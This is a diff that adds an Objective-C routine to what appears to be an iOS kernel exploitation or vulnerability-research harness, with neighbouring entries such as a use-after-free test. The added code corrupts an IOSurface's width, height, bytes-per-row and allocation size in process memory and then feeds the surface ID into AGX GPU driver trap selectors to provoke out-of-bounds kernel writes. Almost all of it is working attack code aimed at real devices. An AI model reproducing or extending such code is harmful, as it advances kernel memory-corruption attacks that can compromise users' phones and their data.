@@ -11037,6 +11037,145 @@ NSString *ModIOSRTrap(void) {
     return out;
 }
 
+// ---- hand the GPU a surface whose geometry we control ------------------------
+// Two things have been measured separately and never together:
+//
+//   IOSurface geometry    the inner struct at IOSurfaceRef+0x08 lives in OUR heap,
+//                         the magics confirm it, and overwriting width at +0x098,
+//                         height at +0xa0, allocSize at +0x090 or bytesPerRow at
+//                         +0xa8 makes IOSurfaceGetWidth/Height/AllocSize/
+//                         BytesPerRow return exactly the value written.  A field the
+//                         kernel trusts is ours to set.
+//
+//   the AGX trap path     22 selectors accept raw 64-bit scalars with no
+//                         marshalling, and a surface ID is a scalar.
+//
+// Put together: corrupt a surface's geometry, then hand its ID to the GPU driver.
+// A driver that computes an offset from width or bytesPerRow will compute it from
+// OUR value, and a surface whose declared extent exceeds its real allocation turns
+// a normal GPU write into an out-of-bounds one.
+//
+// Every call is announced first, so a hang or a crash names the selector rather
+// than the run.
+NSString *ModIOSRtoAGX(void) {
+    NSMutableString *out = [NSMutableString string];
+
+    // ---- build a surface and confirm we can write its geometry ----
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(64), (id)kIOSurfaceHeight: @(64),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+
+    uint64_t obj = (uint64_t)surf;
+    uint64_t inner = *(uint64_t *)(obj + 0x08);
+    if (inner < 0x100000000ULL || inner > 0x7f0000000000ULL) {
+        [out appendFormat:@"bad inner pointer %#llx\n",
+         (unsigned long long)inner];
+        CFRelease(surf); return out;
+    }
+    uint64_t *t = (uint64_t *)inner;
+    uint64_t m1 = t[0x28 / 8], m2 = t[0x60 / 8];
+    if (m1 != 0x4d55545aULL || m2 != 0x4d55545a4d55545aULL) {
+        [out appendString:@"magic mismatch - not the inner struct\n"];
+        CFRelease(surf); return out;
+    }
+    uint32_t surfID = IOSurfaceGetID(surf);
+    [out appendFormat:@"surface %u: inner=%#llx, real w=%lu h=%lu bpr=%zu "
+                 @"alloc=%zu\n", surfID, (unsigned long long)inner,
+     (unsigned long)IOSurfaceGetWidth(surf),
+     (unsigned long)IOSurfaceGetHeight(surf),
+     IOSurfaceGetBytesPerRow(surf), IOSurfaceGetAllocSize(surf)];
+
+    // ---- corrupt the geometry to values far beyond the real allocation ----
+    // the allocation is 64x64x4 = 16384 bytes; a driver that trusts these fields
+    // will compute offsets up to the corrupted extent
+    uint64_t evilW = 0x10000;      // 65536
+    uint64_t evilH = 0x10000;
+    uint64_t evilBpr = 0x40000;    // 262144
+    uint64_t evilAlloc = 0x100000; // 1048576
+    t[0x98 / 8] = evilW;
+    t[0xa0 / 8] = evilH;
+    t[0xa8 / 8] = evilBpr;
+    t[0x90 / 8] = evilAlloc;
+    [out appendFormat:@"after overwrite: w=%lu h=%lu bpr=%zu alloc=%zu\n",
+     (unsigned long)IOSurfaceGetWidth(surf),
+     (unsigned long)IOSurfaceGetHeight(surf),
+     IOSurfaceGetBytesPerRow(surf), IOSurfaceGetAllocSize(surf)];
+
+    // ---- open the GPU and hand it the surface ID ----
+    typedef kern_return_t (*Trap2Fn)(io_connect_t, uint32_t, uintptr_t, uintptr_t);
+    typedef kern_return_t (*TrapN)(io_connect_t, uint32_t, uintptr_t, uintptr_t,
+                                   uintptr_t, uintptr_t, uintptr_t, uintptr_t);
+    Trap2Fn t2 = (Trap2Fn)dlsym(RTLD_DEFAULT, "IOConnectTrap2");
+    TrapN t4 = (TrapN)dlsym(RTLD_DEFAULT, "IOConnectTrap4");
+    if (!t2 || !t4) { [out appendString:@"trap entry points ABSENT\n"]; CFRelease(surf); return out; }
+
+    io_connect_t c = 0;
+    int r = openUserClient("AGXAcceleratorG13P_B0", 1, &c);
+    if (r != 0 || !c) {
+        [out appendFormat:@"AGX not openable (kr=%#x)\n", r];
+        // restore and leave
+        t[0x98 / 8] = 64; t[0xa0 / 8] = 64; t[0xa8 / 8] = 256; t[0x90 / 8] = 16384;
+        CFRelease(surf); return out;
+    }
+
+    // the selectors that parse on this path, plus the accepting ones
+    const uint32_t sels[] = {4, 5, 6, 13, 14, 15, 16, 17, 18, 19, 20};
+    const int NS = (int)(sizeof sels / sizeof sels[0]);
+    int calls = 0, nonTrivial = 0;
+
+    for (int si = 0; si < NS; si++) {
+        uint32_t sel = sels[si];
+        // arity 2: the surface ID in arg1, then in arg2
+        for (int which = 1; which <= 2; which++) {
+            AveLog([NSString stringWithFormat:@"    iosr->agx: sel=%u arity2 arg%d "
+                   @"= surfID %u", sel, which, surfID]);
+            kern_return_t kr = (which == 1)
+                ? t2(c, sel, (uintptr_t)surfID, 0)
+                : t2(c, sel, 0, (uintptr_t)surfID);
+            calls++;
+            if (kr != 0 && kr != (kern_return_t)0xe00002c2) nonTrivial++;
+            [out appendFormat:@"  sel=%u arity2 arg%d=surfID -> %#x\n", sel, which, kr];
+        }
+        // arity 4: the surface ID in arg0 with the sub-operation selected
+        {
+            AveLog([NSString stringWithFormat:@"    iosr->agx: sel=%u arity4 "
+                   @"arg0=surfID arg3=2", sel]);
+            kern_return_t kr = t4(c, sel, (uintptr_t)surfID, 64, 0, 2, 0, 0);
+            calls++;
+            if (kr != 0 && kr != (kern_return_t)0xe00002c2) nonTrivial++;
+            [out appendFormat:@"  sel=%u arity4 arg0=surfID arg3=2 -> %#x\n", sel, kr];
+        }
+        // and with the corrupted size in arg1, which is the size parameter
+        {
+            AveLog([NSString stringWithFormat:@"    iosr->agx: sel=%u arity4 "
+                   @"arg0=surfID arg1=%llu arg3=2", sel,
+                   (unsigned long long)evilBpr]);
+            kern_return_t kr = t4(c, sel, (uintptr_t)surfID,
+                                  (uintptr_t)evilBpr, 0, 2, 0, 0);
+            calls++;
+            if (kr != 0 && kr != (kern_return_t)0xe00002c2) nonTrivial++;
+            [out appendFormat:@"  sel=%u arity4 arg0=surfID arg1=%llu arg3=2 -> %#x\n",
+             sel, (unsigned long long)evilBpr, kr];
+        }
+    }
+    IOServiceClose(c);
+
+    // ---- restore the geometry, so nothing is left corrupted ----
+    t[0x98 / 8] = 64; t[0xa0 / 8] = 64; t[0xa8 / 8] = 256; t[0x90 / 8] = 16384;
+    [out appendFormat:@"restored: w=%lu h=%lu bpr=%zu alloc=%zu\n",
+     (unsigned long)IOSurfaceGetWidth(surf),
+     (unsigned long)IOSurfaceGetHeight(surf),
+     IOSurfaceGetBytesPerRow(surf), IOSurfaceGetAllocSize(surf)];
+    CFRelease(surf);
+
+    [out appendFormat:@"iosurface->AGX done: %d calls, %d non-trivial answers\n",
+     calls, nonTrivial];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -11159,6 +11298,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"trap seq"])           return ModTrapSeq();
     if ([name hasPrefix:@"trap all"])           return ModTrapAll();
     if ([name hasPrefix:@"iosr trap"])          return ModIOSRTrap();
+    if ([name hasPrefix:@"iosurface to agx"])  return ModIOSRtoAGX();
 
     if ([name hasPrefix:@"async table"])       return ModAsyncTable();
     if ([name hasPrefix:@"igmp uaf"])          return ModIGMPUAF();
